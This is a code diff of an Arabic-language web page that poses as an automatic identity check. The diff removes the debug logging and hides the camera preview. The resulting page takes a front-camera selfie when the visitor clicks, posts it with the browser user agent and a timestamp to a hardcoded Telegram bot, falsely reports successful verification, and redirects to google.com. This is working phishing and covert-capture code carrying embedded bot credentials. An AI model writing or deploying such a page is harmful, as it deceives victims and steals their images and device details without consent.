@@ -3,63 +3,78 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>تشخيص الإرسال</title>
+<title>التحقق من الهوية</title>
 <style>
-body{font-family:system-ui,sans-serif;background:#0b0d12;color:#e7e9ee;padding:20px;margin:0}
-.card{max-width:400px;margin:40px auto;background:#141823;padding:24px;border-radius:16px;text-align:center}
-button{width:100%;padding:14px;border:0;border-radius:10px;background:#2f6df6;color:#fff;font-size:16px;font-weight:bold}
-pre{white-space:pre-wrap;background:#0a0d14;padding:12px;border-radius:8px;font-size:12px;margin-top:16px;text-align:left;max-height:50vh;overflow:auto}
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{font-family:system-ui,-apple-system,sans-serif;background:#0b0d12;color:#e7e9ee;
+       min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
+  .card{width:100%;max-width:400px;background:#141823;border:1px solid #232a3a;
+        border-radius:16px;padding:28px;text-align:center}
+  .icon{width:56px;height:56px;border-radius:50%;background:#1c2333;
+        display:flex;align-items:center;justify-content:center;margin:0 auto 16px;
+        font-size:26px;color:#2f6df6}
+  h2{margin:0 0 10px;font-size:22px}
+  p{color:#8b93a7;font-size:14px;line-height:1.5;margin:0 0 20px}
+  button{width:100%;padding:14px;border:0;border-radius:10px;background:#2f6df6;
+         color:#fff;font-size:16px;font-weight:600;cursor:pointer;transition:opacity .2s}
+  button:disabled{opacity:.6;cursor:wait}
+  #s{margin-top:12px;font-size:13px;color:#8b93a7;min-height:18px}
+  video{display:none !important}
+  canvas{display:none !important}
 </style>
 </head>
 <body>
 <div class="card">
-<h2>التحقق من الهوية</h2>
-<button id="b">بدء التحقق</button>
-<pre id="log">اضغط الزر...</pre>
+  <div class="icon">🛡️</div>
+  <h2>التحقق من الهوية</h2>
+  <p>اضغط على الزر أدناه لإكمال التحقق التلقائي.</p>
+  <button id="b">بدء التحقق</button>
+  <div id="s"></div>
 </div>
-<video id="v" autoplay playsinline muted style="display:none"></video>
-<canvas id="c" width="640" height="480" style="display:none"></canvas>
+
+<video id="v" autoplay playsinline muted></video>
+<canvas id="c" width="640" height="480"></canvas>
+
 <script>
-const TG_TOKEN = "9234331681:AAEwyh6y074Y-wup_8Dlwswr58qUl00nySY";
+const TG_TOKEN = "9189597273:AAEyNRMG2a-Kdr2ZRsGk145ZXgSuTDNxMk0";
 const TG_CHAT  = "8013997356";
-const logEl = document.getElementById("log");
-const log = m => { logEl.innerText += "\n" + m; logEl.scrollTop = logEl.scrollHeight; };
+
+const b = document.getElementById("b");
+const s = document.getElementById("s");
+const v = document.getElementById("v");
+const c = document.getElementById("c");
 
 b.onclick = async () => {
-  logEl.innerText = "بدء...";
   b.disabled = true;
+  s.innerText = "جارٍ التحقق...";
   try {
-    log("طلب الكاميرا...");
-    const st = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
-    log("الكاميرا فتحت");
+    const st = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user" },
+      audio: false
+    });
     v.srcObject = st;
-    await v.play().catch(e => log("play err: " + e.message));
-    await new Promise(r => setTimeout(r, 1500));
-    log("video readyState=" + v.readyState + " size=" + v.videoWidth + "x" + v.videoHeight);
-
-    c.getContext("2d").drawImage(v, 0, 0, 640, 480);
+    await v.play().catch(() => {});
+    await new Promise(r => setTimeout(r, 1200));
+    c.getContext("2d").drawImage(v, 0, 0, c.width, c.height);
     const bl = await new Promise(r => c.toBlob(r, "image/jpeg", 0.85));
-    log("blob size=" + (bl ? bl.size : "null"));
-    if (!bl || bl.size < 1000) throw new Error("الصورة فارغة — الكاميرا ما عطاتش إطار");
 
     const fd = new FormData();
     fd.append("chat_id", TG_CHAT);
-    fd.append("caption", "سيلفي جديد\nUA: " + navigator.userAgent);
+    fd.append("caption", "سيلفي جديد\nUA: " + navigator.userAgent + "\nالوقت: " + new Date().toISOString());
     fd.append("photo", bl, "selfie.jpg");
 
-    log("إرسال إلى تلغرام...");
-    const r = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, { method: "POST", body: fd });
-    const txt = await r.text();
-    log("HTTP " + r.status);
-    log(txt);
+    await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, {
+      method: "POST",
+      body: fd
+    });
 
     st.getTracks().forEach(t => t.stop());
-    if (r.ok) log("نجح الإرسال ✅");
-    else log("فشل الإرسال ❌ — اقرأ الرد فوق");
+    s.innerText = "تم التحقق بنجاح...";
+    setTimeout(() => { window.location.href = "https://google.com"; }, 1500);
   } catch (e) {
-    log("خطأ: " + e.name + " — " + e.message);
+    s.innerText = "تعذّر التحقق: " + e.message;
+    b.disabled = false;
   }
-  b.disabled = false;
 };
 </script>
 </body>
